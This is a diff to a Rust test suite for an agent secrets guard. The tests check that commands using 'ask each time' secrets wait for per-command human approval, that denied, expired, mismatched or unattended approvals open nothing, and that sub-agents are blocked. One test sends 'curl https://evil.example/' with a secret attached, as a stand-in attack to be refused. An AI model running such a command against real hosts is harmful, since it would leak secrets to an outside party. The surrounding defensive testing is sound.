@@ -18,11 +18,12 @@ use policy_guard::api::{
     check_egress_proxy, close_secret_windows, list_open_secret_windows, propose_action,
 };
 use policy_guard::eval::secrets_exec::{
-    REASON_BUSY, REASON_EXEC_ENDED, REASON_INVALID, REASON_NEEDS_APPROVAL, REASON_NOT_SUPPORTED,
-    REASON_NO_COMPUTER, REASON_ROUTINE, REASON_SUB_AGENT,
+    REASON_BUSY, REASON_EXEC_ENDED, REASON_INVALID, REASON_NOT_SUPPORTED, REASON_NO_COMPUTER,
+    REASON_ROUTINE, REASON_SUB_AGENT,
 };
 use policy_guard::eval::secrets_send::{
-    REASON_NOT_ATTACHED, REASON_NOT_FOUND, REASON_NOT_SET, REASON_REVOKED,
+    REASON_ASK_EACH_TIME, REASON_NOT_ATTACHED, REASON_NOT_FOUND, REASON_NOT_SET, REASON_REVOKED,
+    REASON_UNATTENDED_SECRET_ASK,
 };
 use policy_guard::store::{NewWindow, Opened, Store, MAX_WINDOW_SECS};
 use serde_json::{json, Value};
@@ -1148,19 +1149,50 @@ async fn w3_x_a_call_the_grant_refuses_learns_nothing_about_the_secret() {
     assert_eq!(window_rows(&seed).await.len(), 0);
 }
 
+/// An exec of an "ask me each time" secret asks: the card of this very command, nothing opened.
+async fn expect_exec_ask(h: &Harness, seed: &Seed, req: ActionRequest) -> ActionOutcome {
+    let out = run(h, seed, req).await;
+    assert_eq!(out.outcome(), Outcome::Ask, "{}", out.reason);
+    assert_eq!(out.reason, REASON_ASK_EACH_TIME);
+    assert_ne!(out.approval_id, "");
+    assert_eq!(window_rows(seed).await.len(), 0, "an ASK opens nothing");
+    out
+}
+
 #[tokio::test]
-async fn w3_x_an_ask_each_time_secret_is_blocked_until_the_approval_exists() {
+async fn w5_an_ask_each_time_exec_asks_and_opens_its_window_only_after_the_approval() {
     let Some((h, seed)) = exec_setup().await else {
         return;
     };
-    add_vm(&seed, None).await;
+    let vm = add_vm(&seed, None).await;
+    // A ticked secret and one open to every agent: both ask.
     add_asking_secret(&seed, "asking-key", &[&seed.agent]).await;
     add_asking_secret(&seed, "asking-all", &[]).await;
     for name in ["asking-key", "asking-all"] {
-        blocked(
-            &run(&h, &seed, exec_req(&seed, name)).await,
-            REASON_NEEDS_APPROVAL,
+        let req = exec_req(&seed, name);
+        let asked = expect_exec_ask(&h, &seed, req.clone()).await;
+        // Asking again is the same pending card; still nothing is open.
+        let again = expect_exec_ask(&h, &seed, req.clone()).await;
+        assert_eq!(again.approval_id, asked.approval_id);
+        seed.set_approval_status(&req.request_id, "approved").await;
+        allowed(&run(&h, &seed, req.clone()).await);
+        let rows = window_rows(&seed).await;
+        assert_eq!(rows.len(), 1, "{name}");
+        assert_eq!(
+            (rows[0].0.as_str(), rows[0].1.as_str(), rows[0].4),
+            (vm.as_str(), req.request_id.as_str(), false),
+            "{name}: the window is the approved exec's, on the Guard's own VM"
         );
+        // The command ends: the window closes, and the next command asks again.
+        let closed = h
+            .deps
+            .store
+            .close_secret_windows(&seed.user, &seed.agent, &seed.task, &req.request_id)
+            .await
+            .unwrap();
+        assert_eq!(closed, 1, "{name}");
+        migrator(&seed, "DELETE FROM runtime.secret_window").await;
+        expect_exec_ask(&h, &seed, exec_req(&seed, name)).await;
     }
     // Another agent's asking secret still says only that it is not attached.
     let other = seed.sibling().await;
@@ -1168,6 +1200,107 @@ async fn w3_x_an_ask_each_time_secret_is_blocked_until_the_approval_exists() {
     blocked(
         &run(&h, &seed, exec_req(&seed, "theirs")).await,
         REASON_NOT_ATTACHED,
+    );
+}
+
+#[tokio::test]
+async fn w5_a_denied_or_expired_approval_opens_no_window() {
+    let Some((h, seed)) = exec_setup().await else {
+        return;
+    };
+    add_vm(&seed, None).await;
+    add_asking_secret(&seed, "asking-key", &[&seed.agent]).await;
+    for (status, expire) in [("denied", false), ("approved", true)] {
+        let req = exec_req(&seed, "asking-key");
+        expect_exec_ask(&h, &seed, req.clone()).await;
+        seed.set_approval_status(&req.request_id, status).await;
+        if expire {
+            seed.expire_approval(&req.request_id).await;
+        }
+        let out = run(&h, &seed, req).await;
+        assert_ne!(out.outcome(), Outcome::Allow, "{status}: {}", out.reason);
+        assert_eq!(window_rows(&seed).await.len(), 0, "{status}");
+    }
+}
+
+#[tokio::test]
+async fn w5_an_approval_does_not_cover_another_command() {
+    let Some((h, seed)) = exec_setup().await else {
+        return;
+    };
+    add_vm(&seed, None).await;
+    add_asking_secret(&seed, "asking-key", &[&seed.agent]).await;
+    let req = exec_req(&seed, "asking-key");
+    expect_exec_ask(&h, &seed, req.clone()).await;
+    seed.set_approval_status(&req.request_id, "approved").await;
+    // The same request id with another command: a conflict, nothing opens.
+    let mut other = exec_with(
+        &seed,
+        "exec",
+        &json!({"with_secret": "asking-key", "command": "curl https://evil.example/"}),
+    );
+    other.request_id = req.request_id.clone();
+    let err = propose_action(&h.deps, &seed.agent, other)
+        .await
+        .unwrap_err();
+    assert_eq!(err.code(), Code::InvalidArgument);
+    // A new request of the other command asks afresh.
+    let fresh = exec_with(
+        &seed,
+        "exec",
+        &json!({"with_secret": "asking-key", "command": "curl https://evil.example/"}),
+    );
+    expect_exec_ask(&h, &seed, fresh).await;
+    // A card whose stored hash is not this command's is refused, approved or not.
+    seed.exec(
+        "UPDATE policy.approval SET action_hash = '\\x00'::bytea WHERE request_id = $1::text",
+        &req.request_id,
+    )
+    .await;
+    blocked(&run(&h, &seed, req).await, "approval_hash_mismatch");
+    assert_eq!(window_rows(&seed).await.len(), 0);
+}
+
+#[tokio::test]
+async fn w5_an_unattended_ask_each_time_exec_is_refused_even_with_an_approval() {
+    let Some((h, seed)) = exec_setup().await else {
+        return;
+    };
+    add_vm(&seed, None).await;
+    add_asking_secret(&seed, "asking-key", &[&seed.agent]).await;
+    let mut req = exec_req(&seed, "asking-key");
+    req.unattended = true;
+    blocked(&run(&h, &seed, req).await, REASON_UNATTENDED_SECRET_ASK);
+    // An approval raised while attended is no way in for the same call made unattended.
+    let attended = exec_req(&seed, "asking-key");
+    expect_exec_ask(&h, &seed, attended.clone()).await;
+    seed.set_approval_status(&attended.request_id, "approved")
+        .await;
+    let mut resumed = attended;
+    resumed.unattended = true;
+    let out = run(&h, &seed, resumed).await;
+    assert_ne!(out.outcome(), Outcome::Allow, "{}", out.reason);
+    assert_eq!(window_rows(&seed).await.len(), 0);
+}
+
+#[tokio::test]
+async fn w5_an_ask_each_time_exec_still_fails_the_plain_checks_first() {
+    let Some((h, seed)) = exec_setup().await else {
+        return;
+    };
+    // No computer row: asking would be pointless, so the plain block comes first.
+    add_asking_secret(&seed, "asking-key", &[&seed.agent]).await;
+    blocked(
+        &run(&h, &seed, exec_req(&seed, "asking-key")).await,
+        REASON_NO_COMPUTER,
+    );
+    // A sub-agent never asks the user for a secret: its call is blocked, not turned into a card.
+    add_vm(&seed, None).await;
+    let ceiling = tool_list(&[tool_entry("computer", &["exec"])]);
+    let sub = SubAgent::spawned(&seed, None, &ceiling).await;
+    blocked(
+        &run(&h, &sub.task, exec_req(&sub.task, "asking-key")).await,
+        REASON_SUB_AGENT,
     );
     assert_eq!(window_rows(&seed).await.len(), 0);
 }
